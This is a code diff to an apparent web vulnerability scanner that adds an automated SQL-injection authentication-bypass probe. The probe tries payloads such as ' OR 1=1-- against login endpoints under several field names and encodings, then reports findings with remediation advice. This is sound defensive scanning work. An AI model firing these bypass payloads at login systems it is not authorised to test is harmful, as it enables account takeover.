@@ -1677,43 +1677,107 @@ async function probeApiEndpoint(scanId, endpointUrl, baseResp, baseBody, ep, opt
     //    baseline bad-credential attempt is refused means the login query
     //    concatenates user input (classic authentication bypass).
     if (config.scanner.scanDiscovery.postProbe && isAuthEndpoint && !scanCancelled() && !scanBudgetExhausted()) {
-        const postJson = (email) => JSON.stringify({ email, password: 'vulnix-invalid-password' });
-        const baselineResp = await fetchSafe(endpointUrl.toString(), {
+        await checkAuthBypass(scanId, endpointUrl);
+    }
+}
+
+// Credential bypass payloads and the field-name / encoding combinations a login
+// endpoint might use. A single fixed payload (e.g. admin'--) misses targets
+// whose first user row is not literally "admin"; ' OR 1=1-- selects the first
+// row whatever its name, which is why Juice Shop needs it.
+const AUTH_BYPASS_PAYLOADS = ["' OR 1=1--", "admin'--", "' OR '1'='1'--"];
+const AUTH_FIELD_SETS = [
+    { user: 'email', pass: 'password' },
+    { user: 'username', pass: 'password' },
+    { user: 'user', pass: 'pass' },
+    { user: 'uid', pass: 'passw' },
+];
+const AUTH_INVALID_USER = 'vulnix-nonexistent@invalid.invalid';
+const AUTH_INVALID_PASS = 'vulnix-invalid-password';
+
+/** Build a login request body in the requested encoding. */
+function authLoginBody(encoding, fields) {
+    if (encoding === 'form') {
+        return { contentType: 'application/x-www-form-urlencoded', body: new URLSearchParams(fields).toString() };
+    }
+    return { contentType: 'application/json', body: JSON.stringify(fields) };
+}
+
+/**
+ * A login response that looks authenticated: a session/JWT token or cookie, or
+ * a success flag - not merely any HTTP 200 (many logins return 200 with an
+ * error body on bad credentials).
+ */
+function looksAuthenticated(status, body, setCookie) {
+    if (status >= 400) return false;
+    if (setCookie && /(?:session|sid|auth|token|jwt|connect\.sid|phpsessid)/i.test(setCookie)) return true;
+    if (/"?(?:token|authentication|access_token|jwt|bearer)"?\s*[:=]/i.test(body)) return true;
+    if (/"success"\s*:\s*true|\blogin\s+success|welcome\b|sign\s*ed?\s*in|dashboard/i.test(body)) return true;
+    return false;
+}
+
+/**
+ * Authentication-bypass probe for a login endpoint. Establishes a refused
+ * baseline per field-set/encoding, then tries SQL bypass payloads; a payload
+ * that turns a refusal into an authenticated response is reported. Bounded so a
+ * single endpoint cannot exhaust the scan's request budget.
+ */
+async function checkAuthBypass(scanId, endpointUrl, opts = {}) {
+    const fieldSets = opts.fieldSets || AUTH_FIELD_SETS;
+    const encodings = opts.encodings || ['json', 'form'];
+    const maxRequests = opts.maxRequests || 36;
+    let requests = 0;
+    const url = endpointUrl.toString();
+
+    const send = async (encoding, fields) => {
+        const { contentType, body } = authLoginBody(encoding, fields);
+        const resp = await fetchSafe(url, {
             method: 'POST',
-            headers: { 'Content-Type': 'application/json', 'User-Agent': UA },
-            body: postJson('definitely-not-a-real-user@invalid.invalid'),
+            // Do not follow the post-login redirect: the 302 itself, with its
+            // Set-Cookie, is the authentication signal.
+            redirect: 'manual',
+            headers: { 'Content-Type': contentType, 'User-Agent': UA },
+            body,
         }, 8000);
-        if (!baselineResp) {
-            addEvent(scanId, 'api_endpoints', 'warning', 'Login Endpoint Unreachable',
-                `POST ${endpointUrl.pathname} timed out — authentication bypass could not be tested.`, { severity: 'info' });
-            return;
-        }
-        const bypassResp = await fetchSafe(endpointUrl.toString(), {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json', 'User-Agent': UA },
-            body: postJson("admin'--"),
-        }, 8000);
-        if (!bypassResp) {
-            addEvent(scanId, 'api_endpoints', 'warning', 'Login Probe Timed Out',
-                `POST ${endpointUrl.pathname} (injected credentials) timed out — authentication bypass could not be confirmed.`, { severity: 'info' });
-            return;
-        }
-        if (baselineResp.status >= 400 && bypassResp.status === 200) {
-            let bypassBody = '';
-            try { bypassBody = await bypassResp.text(); } catch { /* ignore */ }
-            addVuln(scanId, {
-                type: 'sql_injection', severity: 'critical',
-                title: 'SQL Injection — Authentication Bypass',
-                description: `Login endpoint ${endpointUrl.pathname} accepts the credential "admin'--" (HTTP ${bypassResp.status}) while the baseline bad credential is refused (HTTP ${baselineResp.status}).`,
-                affectedEndpoint: endpointUrl.toString(),
-                payload: JSON.stringify({ email: "admin'--" }),
-                evidence: `Baseline: HTTP ${baselineResp.status}; bypass: HTTP ${bypassResp.status}.`,
-                aiExplanation: 'The authentication query concatenates user input into SQL, so a string terminator bypasses the credential check.',
-                exploitation: 'Attackers log in as any account (commonly the first/admin row) without knowing the password.',
-                remediation: 'Parameterize the credential query; never concatenate login input into SQL.',
-                cvssScore: 9.8,
-                confidence: 0.9,
-            });
+        requests += 1;
+        if (!resp) return null;
+        let text = '';
+        try { text = await resp.text(); } catch { /* ignore */ }
+        let setCookie = '';
+        try { setCookie = resp.headers.get('set-cookie') || ''; } catch { /* ignore */ }
+        return { status: resp.status, body: text, setCookie };
+    };
+
+    for (const set of fieldSets) {
+        for (const encoding of encodings) {
+            if (scanCancelled() || scanBudgetExhausted() || requests >= maxRequests) return;
+            const baseline = await send(encoding, { [set.user]: AUTH_INVALID_USER, [set.pass]: AUTH_INVALID_PASS });
+            // No baseline, or the endpoint accepts junk credentials anyway:
+            // there is nothing to bypass, so this combination tells us nothing.
+            if (!baseline) continue;
+            if (looksAuthenticated(baseline.status, baseline.body, baseline.setCookie) || baseline.status < 400) continue;
+
+            for (const payload of AUTH_BYPASS_PAYLOADS) {
+                if (scanCancelled() || scanBudgetExhausted() || requests >= maxRequests) return;
+                const attempt = await send(encoding, { [set.user]: payload, [set.pass]: AUTH_INVALID_PASS });
+                if (!attempt) continue;
+                if (looksAuthenticated(attempt.status, attempt.body, attempt.setCookie)) {
+                    addVuln(scanId, {
+                        type: 'sql_injection', severity: 'critical',
+                        title: 'SQL Injection - Authentication Bypass',
+                        description: `Login endpoint ${endpointUrl.pathname} authenticates the credential "${payload}" in the "${set.user}" field (HTTP ${attempt.status}) while the baseline bad credential is refused (HTTP ${baseline.status}).`,
+                        affectedEndpoint: url,
+                        payload: JSON.stringify({ [set.user]: payload, [set.pass]: AUTH_INVALID_PASS }),
+                        evidence: `Baseline bad credential: HTTP ${baseline.status}; injected "${payload}": HTTP ${attempt.status} with an authenticated response (token/cookie/success).`,
+                        aiExplanation: 'The authentication query concatenates user input into SQL, so a string terminator bypasses the credential check.',
+                        exploitation: 'Attackers log in as any account (commonly the first/admin row) without knowing the password.',
+                        remediation: 'Parameterize the credential query; never concatenate login input into SQL.',
+                        cvssScore: 9.8,
+                        confidence: 0.9,
+                    });
+                    return; // one confirmed bypass per endpoint is enough
+                }
+            }
         }
     }
 }
@@ -2595,6 +2659,7 @@ module.exports = {
     checkOpenRedirect,
     checkSensitiveFiles,
     checkHttpMethods,
+    checkAuthBypass,
     checkRateLimit,
     checkTechnologyFingerprint,
     checkCommandInjection,
